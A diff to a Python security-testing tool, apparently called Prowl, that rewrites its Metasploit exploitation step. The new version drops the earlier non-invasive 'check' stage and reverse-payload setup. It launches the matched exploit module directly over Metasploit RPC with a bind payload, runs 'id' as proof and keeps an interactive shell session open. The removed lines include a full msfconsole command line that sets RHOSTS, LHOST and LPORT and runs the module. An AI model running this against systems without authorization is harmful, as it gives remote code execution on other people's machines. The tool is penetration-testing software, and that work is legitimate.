@@ -26,9 +26,9 @@ from urllib.parse import urlparse, parse_qs, urlencode, urlunparse, urljoin
 
 import requests
 
-from tools import (which, _run, nuclei_replay, nuclei_tags, msf_search, msf_check,
-                   msf_enabled, msf_exploit, _detect_lhost, modules_for_cve, modules_for_tech,
-                   modules_for_service)
+from tools import (which, _run, nuclei_replay, nuclei_tags, msf_search,
+                   msf_enabled, modules_for_cve, modules_for_tech, modules_for_service)
+import msfrpc
 
 UA = "Prowl/0.1 (+security-testing)"
 
@@ -2514,128 +2514,76 @@ def cve_confirm(url, probe=None):
 # ---- service exploitation (Metasploit, confirm-before-launch) ----
 
 def cve_exploit(url, probe=None):
-    """Map a service's CVE to a Metasploit module and work through it in three confirmed
-    steps, each louder than the last and each requiring an explicit click: (1) find the
-    module (from the correlation index first, then a live search) and offer the check;
-    (2) run the module's `check`, which verifies exploitability without opening a shell;
-    (3) launch the exploit for real, with an auto-detected LHOST and a reverse payload,
-    open a session, prove access, then kill the session so nothing lingers."""
+    """Exploit a service through Metasploit, guided in two explicit, escalating clicks:
+    (1) resolve the module (from the correlation index first, then a live search) and
+    offer to launch; (2) on the loudest confirmation, launch the exploit for real over
+    the local Metasploit RPC with a bind payload (so nothing has to call back to the
+    NATed container), open a session, prove code execution, and keep the session alive
+    so the interface can open an interactive shell on it."""
     probe = probe or {}
     lang = probe.get("_lang", "en")
     host = probe.get("host")
     port = probe.get("port")
     product = probe.get("product", "")
     version = probe.get("version", "")
+    service = probe.get("service", "")
     cve_ids = [c for c in (probe.get("cve_ids") or []) if c]
 
     if not msf_enabled():
         return _result(
             "unsupported",
             L(lang,
-              "Metasploit is not available in this engine, so Prowl can't run the exploit here. It ships "
-              "in the autonomous image; run the exploit from a machine that has msfconsole if this build lacks it.",
-              "Metasploit n'est pas disponible dans ce moteur, Prowl ne peut donc pas lancer l'exploit ici. Il est "
-              "fourni dans l'image autonome ; lance l'exploit depuis une machine qui a msfconsole si ce build ne l'a pas."),
+              "Metasploit is not available in this engine, so Prowl can't run the exploit here.",
+              "Metasploit n'est pas disponible dans ce moteur, Prowl ne peut donc pas lancer l'exploit ici."),
             severity="High")
     if not host:
         return _result("inconclusive", L(lang, "No target host for this service.",
                                          "Pas d'hôte cible pour ce service."))
 
-    # Phase 3: the user confirmed the launch — fire the exploit for real.
+    # Phase 2: the user confirmed the launch — fire the exploit for real over RPC.
     if probe.get("launch") and probe.get("module"):
         module = probe["module"]
-        lhost = probe.get("lhost") or _detect_lhost(host)
-        lport = int(probe.get("lport") or 4444)
-        if not lhost:
+        if not msfrpc.available():
             return _result(
                 "inconclusive",
-                L(lang, "Could not work out a reachable LHOST for the reverse connection. Set one by hand.",
-                  "Impossible de déterminer un LHOST joignable pour la connexion inverse. Règle-le à la main."))
-        res = msf_exploit(module, host, port, lhost, lport)
-        run_cmd = _repro(["msfconsole", "-q", "-x",
-                          f"use {module}; set RHOSTS {host}; set RPORT {port}; "
-                          f"set LHOST {lhost}; set LPORT {lport}; run"])
-        reopen = L(lang,
-            "To reopen an interactive session, run this in your own msfconsole (it keeps the shell open).",
-            "Pour rouvrir une session interactive, lance ceci dans ton propre msfconsole (il garde le shell ouvert).")
-        if not res:
-            return _result("inconclusive", L(lang, "Could not run Metasploit.",
-                                             "Impossible de lancer Metasploit."), reproduce=run_cmd, explain=reopen)
-        if res["opened"]:
+                L(lang,
+                  "Metasploit is still starting inside the container (it takes a short while after the engine "
+                  "boots). Wait about 30 seconds and click Launch again.",
+                  "Metasploit démarre encore dans le conteneur (ça prend un court instant après le lancement du "
+                  "moteur). Attends une trentaine de secondes puis reclique sur Lancer."))
+        res = msfrpc.run_exploit(module, host, port)
+        if res.get("opened"):
+            sid = res["session_id"]
+            # Run one proof command straight away so the verdict already shows access.
+            proof = msfrpc.session_run(sid, "id")
+            proof_out = (proof.get("output") or "").strip() if proof.get("ok") else ""
             return _result(
                 "present",
                 L(lang,
-                  f"Exploited: {module} opened a session on {host}:{port} (LHOST {lhost}:{lport}). Code "
-                  "execution on the target is confirmed. Prowl ran one proof command and closed the session.",
-                  f"Exploité : {module} a ouvert une session sur {host}:{port} (LHOST {lhost}:{lport}). "
-                  "L'exécution de code sur la cible est confirmée. Prowl a lancé une commande de preuve puis fermé la session."),
-                res["output"][:4000], severity="Critical",
+                  f"Exploited. {module} opened a shell on {host}:{port}. Code execution on the target is "
+                  "confirmed and the session is live below, type commands in it.",
+                  f"Exploité. {module} a ouvert un shell sur {host}:{port}. L'exécution de code sur la cible est "
+                  "confirmée et la session est ouverte ci-dessous, tape des commandes dedans."),
+                (proof_out or res.get("output", ""))[:4000], severity="Critical",
                 impact=L(lang,
-                         "An attacker gets code execution and a shell on the host — full compromise of the service, often of the machine.",
-                         "Un attaquant obtient l'exécution de code et un shell sur l'hôte — compromission totale du service, souvent de la machine."),
-                fix=L(lang, "Patch or take the service offline now; treat the host as compromised and investigate.",
-                      "Corrige ou retire le service maintenant ; considère l'hôte comme compromis et enquête."),
-                reproduce=run_cmd, explain=reopen)
+                         "An attacker gets code execution and a shell on the host, a full compromise of the service, often of the machine.",
+                         "Un attaquant obtient l'exécution de code et un shell sur l'hôte, une compromission totale du service, souvent de la machine."),
+                fix=L(lang, "Patch or take the service offline now, and treat the host as compromised.",
+                      "Corrige ou retire le service maintenant, et considère l'hôte comme compromis."),
+                session={"id": sid, "type": res.get("session_type", ""),
+                         "host": host, "port": port, "module": module})
         return _result(
             "not_present",
             L(lang,
-              f"{module} ran but no session opened against {host}:{port}. The exploit did not land — the "
-              "target may be patched, the payload may be blocked, or LHOST may be unreachable from the target.",
-              f"{module} s'est exécuté mais aucune session ne s'est ouverte sur {host}:{port}. L'exploit n'a pas "
-              "abouti — la cible est peut-être corrigée, le payload bloqué, ou le LHOST injoignable depuis la cible."),
-            res["output"][:4000], reproduce=run_cmd, explain=reopen)
+              f"{module} ran but no shell opened on {host}:{port}. The exploit did not land, the target may be "
+              "patched or this specific service version is not the vulnerable one.",
+              f"{module} s'est exécuté mais aucun shell ne s'est ouvert sur {host}:{port}. L'exploit n'a pas "
+              "abouti, la cible est peut-être corrigée ou cette version précise du service n'est pas la vulnérable."),
+            (res.get("output", ""))[:4000])
 
-    # Phase 2: the user confirmed — run the chosen module's check (no payload, no shell).
-    if probe.get("confirm") and probe.get("module"):
-        module = probe["module"]
-        res = msf_check(module, host, port)
-        if not res:
-            return _result("inconclusive", L(lang, "Could not run Metasploit.",
-                                             "Impossible de lancer Metasploit."))
-        launch_confirm = {"attack": "cve_exploit",
-                          "label_en": "Launch exploit (open a session)",
-                          "label_fr": "Lancer l'exploit (ouvrir une session)",
-                          "probe": {"launch": True, "module": module}}
-        if res["verdict"] == "vulnerable":
-            return _result(
-                "present",
-                L(lang, f"Metasploit confirms {host}:{port} is exploitable by {module}.",
-                  f"Metasploit confirme que {host}:{port} est exploitable par {module}."),
-                res["output"][:2000], severity="Critical",
-                impact=L(lang,
-                         "The target passed Metasploit's own exploitability check — a real exploit is very likely to succeed.",
-                         "La cible a passé la vérification d'exploitabilité de Metasploit — un exploit réel a de fortes chances de réussir."),
-                fix=L(lang, "Patch or isolate the service immediately.",
-                      "Corrige ou isole le service immédiatement."),
-                explain=L(lang,
-                          "The next step is the loudest: launch the exploit for real to open a session. Confirm only on an authorized target.",
-                          "L'étape suivante est la plus bruyante : lancer l'exploit pour de vrai afin d'ouvrir une session. Ne confirme que sur une cible autorisée."),
-                confirm=launch_confirm)
-        if res["verdict"] == "safe":
-            return _result(
-                "not_present",
-                L(lang, f"Metasploit's check reports {host}:{port} is not exploitable by {module}.",
-                  f"La vérification de Metasploit indique que {host}:{port} n'est pas exploitable par {module}."),
-                res["output"][:2000])
-        # unknown: the module has no reliable check — let the user launch it anyway, with eyes open.
-        return _result(
-            "inconclusive",
-            L(lang,
-              f"Metasploit couldn't reliably determine exploitability of {host}:{port} with {module} "
-              "(many modules have no check). You can launch it anyway if the service looks right.",
-              f"Metasploit n'a pas pu déterminer de façon fiable l'exploitabilité de {host}:{port} avec {module} "
-              "(beaucoup de modules n'ont pas de check). Tu peux le lancer quand même si le service correspond."),
-            res["output"][:2000],
-            explain=L(lang, "Launching is the loudest step and only makes sense on an authorized target.",
-                      "Le lancement est l'étape la plus bruyante et n'a de sens que sur une cible autorisée."),
-            confirm=launch_confirm)
-
-    # Phase 1: resolve modules and ask to confirm. Nothing is launched here.
-    # The correlation index comes first (instant, offline), then a live Metasploit search.
-    # Order of correlation: CVE, then detected technology, then the open service/port.
-    # Service/port correlation is what catches a target whose version yields no usable
-    # CVE (the open service is still a real attack surface).
-    service = probe.get("service", "")
+    # Phase 1: resolve the module and offer to launch. Nothing is launched here.
+    # Correlation order: CVE, then technology, then the open service/port. Service/port
+    # correlation is what catches a target whose version yields no usable CVE.
     modules = []
     for cid in cve_ids[:6]:
         for m in modules_for_cve(cid):
@@ -2652,35 +2600,33 @@ def cve_exploit(url, probe=None):
         for m in (msf_search(cid) or []):
             if m not in modules:
                 modules.append(m)
-    # Rank real exploit modules ahead of auxiliary ones (scanners, logins), keeping order.
+    # Real exploit modules first (they open a shell), auxiliary ones (scanners) after.
     modules.sort(key=lambda m: 0 if m.startswith("exploit/") else 1)
+    modules = [m for m in modules if m.startswith("exploit/")] or modules
     if not modules:
         return _result(
             "unsupported",
             L(lang,
-              f"No Metasploit module matches these CVEs ({', '.join(cve_ids[:4])}), {product} {version}, or the {service or 'service'} on port {port}.",
-              f"Aucun module Metasploit ne correspond à ces CVE ({', '.join(cve_ids[:4])}), à {product} {version}, ni au service {service or ''} sur le port {port}."))
+              f"No Metasploit exploit module matches this service ({product or service} {version}).",
+              f"Aucun module d'exploit Metasploit ne correspond à ce service ({product or service} {version})."))
     chosen = modules[0]
     src = L(lang, "from Prowl's correlation index" if from_index else "from a live Metasploit search",
             "depuis l'index de corrélation de Prowl" if from_index else "depuis une recherche Metasploit en direct")
-    preview = _repro(["msfconsole", "-q", "-x",
-                      f"use {chosen}; set RHOSTS {host}; set RPORT {port}; check"])
     return _result(
         "info",
         L(lang,
-          f"Found {len(modules)} Metasploit module(s) ({src}). Top match: {chosen}. Confirm to have Prowl "
-          f"run its safe check against {host}:{port} — it verifies exploitability without opening a shell.",
-          f"{len(modules)} module(s) Metasploit trouvé(s) ({src}). Meilleur choix : {chosen}. Confirme pour que "
-          f"Prowl lance sa vérification sûre contre {host}:{port} — elle teste l'exploitabilité sans ouvrir de shell."),
+          f"Best match: {chosen} ({src}). Click Launch to run it against {host}:{port} and try to open a "
+          "shell. This is the loudest step, only on an authorized target.",
+          f"Meilleur choix : {chosen} ({src}). Clique sur Lancer pour l'exécuter contre {host}:{port} et tenter "
+          "d'ouvrir un shell. C'est l'étape la plus bruyante, uniquement sur une cible autorisée."),
         "Modules:\n" + "\n".join(modules[:8]),
         severity="High",
-        reproduce=preview,
         explain=L(lang,
-                  "The check is safe. The louder launch step is offered only after the check confirms the target.",
-                  "La vérification est sûre. L'étape de lancement, plus bruyante, n'est proposée qu'après confirmation par la vérification."),
+                  "Prowl will run the exploit and, if it lands, give you a live terminal on the target right here.",
+                  "Prowl va lancer l'exploit et, s'il aboutit, t'ouvrir un terminal en direct sur la cible ici même."),
         confirm={"attack": "cve_exploit",
-                 "label_en": "Run Metasploit check", "label_fr": "Lancer la vérification Metasploit",
-                 "probe": {"confirm": True, "module": chosen}})
+                 "label_en": "Launch exploit", "label_fr": "Lancer l'exploit",
+                 "probe": {"launch": True, "module": chosen}})
 
 
 # ---- dispatch ----
